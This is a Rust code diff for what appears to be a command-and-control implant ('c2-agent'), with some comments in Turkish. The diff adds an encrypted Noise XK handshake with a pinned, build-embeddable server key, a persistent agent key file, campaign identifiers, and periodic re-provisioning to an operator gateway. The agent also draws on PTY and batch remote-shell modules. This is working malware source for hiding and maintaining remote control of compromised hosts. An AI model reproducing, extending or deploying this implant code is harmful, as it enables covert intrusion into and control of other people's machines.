@@ -4,12 +4,13 @@ use std::sync::{Arc, Mutex};
 use std::time::Duration;
 
 use crate::outbox::{Outbox, SendFn};
+use c2_noise::KeyStore;
 use crate::shell_batch::{BatchShell, BatchState};
 use crate::shell_pty::{DataCallback, PtyShell};
 use c2_protocol::{b64_decode, b64_encode, msg};
 use futures_util::{SinkExt, StreamExt};
 use serde_json::{json, Value};
-use tokio::io::{AsyncBufReadExt, AsyncWriteExt, BufReader};
+use tokio::io::AsyncBufReadExt;
 use tokio::sync::mpsc;
 use tokio::task::JoinHandle;
 use tokio_tungstenite::tungstenite::Message;
@@ -36,6 +37,16 @@ pub struct AgentArgs {
     /// Sunucunun verdiği id + session token'ın tutulduğu dosya.
     #[arg(long, default_value = "c2-agent.state")]
     state: std::path::PathBuf,
+    /// Sunucunun Noise statik public key'i (hex). Build sirasinda
+    /// C2_SERVER_PUBKEY ile de gomulebilir.
+    #[arg(long)]
+    server_pubkey: Option<String>,
+    /// Agent'in kalici statik anahtar dosyasi.
+    #[arg(long, default_value = "c2-agent.key")]
+    key: std::path::PathBuf,
+    /// Handshake prologue'una giren kampanya kimligi.
+    #[arg(long, default_value = "default")]
+    campaign: String,
     /// ws://host:port — ws/http modunda gerekli, dns modunda gerekmez
     #[arg(long)]
     server: Option<String>,
@@ -691,11 +702,29 @@ fn resolved_from_config(config: &Value, hello: &mut Value) -> Result<Resolved, S
     })
 }
 
-async fn provision_loop(gateway: &str, hello: &Value, enroll: Option<&str>) -> Value {
+struct NoiseIdentity {
+    keys: c2_noise::StaticKeys,
+    pinned: [u8; c2_noise::KEY_LEN],
+    campaign: String,
+}
+
+async fn provision_loop(
+    gateway: &str,
+    hello: &Value,
+    enroll: Option<&str>,
+    identity: &NoiseIdentity,
+) -> Value {
     loop {
         let result = tokio::select! {
             _ = tokio::signal::ctrl_c() => std::process::exit(0),
-            result = try_provision(gateway, hello, enroll) => result,
+            result = try_provision(
+                gateway,
+                hello,
+                enroll,
+                &identity.keys,
+                &identity.pinned,
+                &identity.campaign,
+            ) => result,
         };
         match result {
             Ok(config) => return config,
@@ -714,14 +743,10 @@ async fn try_provision(
     gateway: &str,
     hello: &Value,
     enroll: Option<&str>,
+    keys: &c2_noise::StaticKeys,
+    pinned: &[u8; c2_noise::KEY_LEN],
+    campaign: &str,
 ) -> Result<Value, String> {
-    let mut stream = tokio::time::timeout(
-        Duration::from_secs(10),
-        tokio::net::TcpStream::connect(gateway),
-    )
-    .await
-    .map_err(|_| format!("gateway connect timeout {gateway}"))?
-    .map_err(|error| format!("gateway connect {gateway}: {error}"))?;
     let request = json!({
         "type": "provision",
         "token": hello.get("token").cloned().unwrap_or(Value::Null),
@@ -734,22 +759,51 @@ async fn try_provision(
         "session": hello.get("session").cloned().unwrap_or(Value::Null),
         "enroll": enroll,
     });
-    let mut line = request.to_string();
-    line.push('\n');
-    stream
-        .write_all(line.as_bytes())
+    let exchange = async {
+        let mut stream = tokio::net::TcpStream::connect(gateway)
+            .await
+            .map_err(|error| format!("gateway connect {gateway}: {error}"))?;
+        // Noise XK: the server must prove the pinned static key, and we must
+        // prove ours. Nothing above this layer is in the clear.
+        let prologue = c2_noise::prologue(campaign);
+        let mut initiator =
+            c2_noise::Initiator::new(pinned, keys, &prologue).map_err(|error| error.to_string())?;
+        let first = initiator.write(&[]).map_err(|error| error.to_string())?;
+        c2_noise::write_frame(&mut stream, &first)
+            .await
+            .map_err(|error| error.to_string())?;
+        let second = c2_noise::read_frame(&mut stream)
+            .await
+            .map_err(|error| error.to_string())?
+            .ok_or_else(|| "gateway closed during handshake".to_string())?;
+        initiator
+            .read(&second)
+            .map_err(|error| format!("handshake: {error}"))?;
+        let third = initiator.write(&[]).map_err(|error| error.to_string())?;
+        c2_noise::write_frame(&mut stream, &third)
+            .await
+            .map_err(|error| error.to_string())?;
+        let mut transport = initiator
+            .into_transport()
+            .map_err(|error| error.to_string())?;
+        let frame = transport
+            .encrypt(request.to_string().as_bytes())
+            .map_err(|error| error.to_string())?;
+        c2_noise::write_frame(&mut stream, &frame)
+            .await
+            .map_err(|error| error.to_string())?;
+        let reply = c2_noise::read_frame(&mut stream)
+            .await
+            .map_err(|error| error.to_string())?
+            .ok_or_else(|| "gateway closed".to_string())?;
+        let plain = transport
+            .decrypt(&reply)
+            .map_err(|error| error.to_string())?;
+        serde_json::from_slice::<Value>(&plain).map_err(|error| error.to_string())
+    };
+    let value = tokio::time::timeout(Duration::from_secs(15), exchange)
         .await
-        .map_err(|error| format!("gateway write: {error}"))?;
-    let mut reader = BufReader::new(stream);
-    let mut reply = String::new();
-    let read = tokio::time::timeout(Duration::from_secs(10), reader.read_line(&mut reply))
-        .await
-        .map_err(|_| "provision reply timeout".to_string())?
-        .map_err(|error| format!("gateway read: {error}"))?;
-    if read == 0 {
-        return Err("gateway closed".to_string());
-    }
-    let value: Value = serde_json::from_str(reply.trim()).map_err(|error| error.to_string())?;
+        .map_err(|_| format!("provision timeout {gateway}"))??;
     if value.get("type").and_then(Value::as_str) != Some("provision") {
         return Err(value
             .get("error")
@@ -758,6 +812,21 @@ async fn try_provision(
             .to_string());
     }
     Ok(value)
+}
+
+fn pinned_server_key(args: &AgentArgs) -> Result<[u8; c2_noise::KEY_LEN], String> {
+    let text = args
+        .server_pubkey
+        .clone()
+        .or_else(|| std::env::var("C2_SERVER_PUBKEY").ok())
+        .or_else(|| option_env!("C2_SERVER_PUBKEY").map(str::to_string));
+    let Some(text) = text else {
+        return Err(
+            "sunucu public key gerekli: --server-pubkey <hex>, C2_SERVER_PUBKEY ya da build sirasinda C2_SERVER_PUBKEY"
+                .to_string(),
+        );
+    };
+    c2_noise::unhex(&text).map_err(|error| error.to_string())
 }
 
 pub async fn run(args: AgentArgs) {
@@ -806,9 +875,38 @@ pub async fn run(args: AgentArgs) {
         hello["mailbox"] = json!(mailbox);
     }
 
+    // The agent's static Noise keypair. Only needed when talking to a
+    // gateway; without one the transport is configured by hand.
+    let noise_identity = if args.gateway.is_some() {
+        let pinned = match pinned_server_key(&args) {
+            Ok(pinned) => pinned,
+            Err(error) => {
+                eprintln!("{error}");
+                std::process::exit(1);
+            }
+        };
+        let keys = match c2_noise::FileKeyStore::new(&args.key).load_or_create() {
+            Ok(keys) => keys,
+            Err(error) => {
+                eprintln!("agent key: {error}");
+                std::process::exit(1);
+            }
+        };
+        tracing::debug!(public = %keys.public_hex(), "static identity loaded");
+        Some(NoiseIdentity {
+            keys,
+            pinned,
+            campaign: args.campaign.clone(),
+        })
+    } else {
+        None
+    };
+
     let mut resolved = match args.gateway.clone() {
         Some(gateway) => {
-            let reply = provision_loop(&gateway, &hello, args.enroll.as_deref()).await;
+            let identity = noise_identity.as_ref().expect("checked above");
+            let reply =
+                provision_loop(&gateway, &hello, args.enroll.as_deref(), identity).await;
             if let Some(id) = reply
                 .get("agent")
                 .or_else(|| reply.get("id"))
@@ -899,14 +997,25 @@ pub async fn run(args: AgentArgs) {
     if let Some(gateway) = args.gateway.clone() {
         let rt = rt.clone();
         let enroll = args.enroll.clone();
+        let identity = noise_identity;
         tokio::spawn(async move {
+            let Some(identity) = identity else { return };
             loop {
                 tokio::time::sleep(Duration::from_secs(300)).await;
                 let hello = hello_value(&rt);
                 if hello.get("session").is_none() {
                     continue;
                 }
-                match try_provision(&gateway, &hello, None).await {
+                match try_provision(
+                    &gateway,
+                    &hello,
+                    None,
+                    &identity.keys,
+                    &identity.pinned,
+                    &identity.campaign,
+                )
+                .await
+                {
                     Ok(reply) => {
                         if let Some(token) = reply.get("session").and_then(Value::as_str) {
                             let mut updated = hello_value(&rt);
@@ -923,7 +1032,16 @@ pub async fn run(args: AgentArgs) {
                         if let Some(object) = retry.as_object_mut() {
                             object.remove("session");
                         }
-                        match try_provision(&gateway, &retry, Some(enroll)).await {
+                        match try_provision(
+                            &gateway,
+                            &retry,
+                            Some(enroll),
+                            &identity.keys,
+                            &identity.pinned,
+                            &identity.campaign,
+                        )
+                        .await
+                        {
                             Ok(reply) => {
                                 if let Some(token) =
                                     reply.get("session").and_then(Value::as_str)
